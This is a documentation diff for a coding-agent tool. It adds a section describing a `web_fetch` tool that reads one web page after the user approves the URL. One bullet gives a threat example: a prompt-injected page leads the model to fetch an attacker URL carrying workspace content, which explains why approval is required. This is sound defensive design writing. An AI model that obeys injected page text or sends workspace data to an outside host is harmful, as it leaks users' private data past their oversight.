@@ -96,6 +96,29 @@ the git root, plus `~/.mrpip/AGENTS.md` for rules across all projects, and adds
 them to the system prompt, nearest first, 32 KiB in total. Symlinked files and
 directories are skipped. They are read once, so restart after editing them.
 
+### `web_fetch` (#59)
+
+`web_fetch(url)` reads one web page so the model can check current docs, release
+notes and versions instead of guessing. It's a plain GET from your machine: no
+search service, key or quota, and it works with any provider. There is **no
+search**, so the model must already know the URL (docs.rs, crates.io, GitHub
+releases, official docs).
+
+- **Asks first**, like `bash`: the exact URL is shown and fetched only on `y`.
+  It only reads, but a URL can carry data out (a prompt-injected page could ask
+  the model to fetch `https://attacker/?q=<workspace content>`), so approval is
+  the boundary. Approved fetches can reach any host your machine can, including
+  `localhost` and private networks.
+- Only `http`/`https`. Redirects are followed (the final URL is returned). 30 s
+  timeout, at most 2 MiB downloaded and 32 KiB of text returned (truncation is
+  reported).
+- HTML is reduced to plain text (tags, comments, scripts and styles dropped,
+  entities decoded). Text, JSON and XML are returned as-is; anything else is
+  refused. A non-2xx status is a `failed` result that still carries the body.
+- Shows as `tool: web_fetch url="…"` then `result: ok (N bytes)` or
+  `result: failed (status=404)`. The page text appears only with `--verbose`,
+  and is in the session log like other tool results.
+
 ### `web_search` (#54)
 
 `web_search = on` (or `MRPIP_WEB_SEARCH=on`) adds the provider's hosted
@@ -113,7 +136,7 @@ since it only reads.
 - Off by default because only some Responses servers run it. OpenAI's does; a
   server without it may return an HTTP error (shown as usual), or may ignore the
   tool silently. The OpenCode router currently drops it silently, so the model
-  answers without searching.
+  answers without searching. `web_fetch` works everywhere, but needs a known URL.
 
 ### `bash` and the approval prompt (#14, #15)
 
@@ -359,7 +382,7 @@ These library events contain private data: consumers must filter before displayi
 or storing them. The terminal cancels on event-output failure and awaits tool/history
 finalization before returning the IO error.
 
-The binary registers `read_file`, `list_files`, `code_search`, `bash` and `edit_file` unless tools are off (`--no-tools` or `api = anthropic`).
+The binary registers `read_file`, `list_files`, `code_search`, `bash`, `edit_file` and `web_fetch` unless tools are off (`--no-tools` or `api = anthropic`).
 Actual-binary mock tests exercise recursive listings followed by real file reads,
 recoverable traversal/missing/non-directory errors, optional listing paths,
 exact call-ID pairing, and native reasoning replay in subsequent requests with both
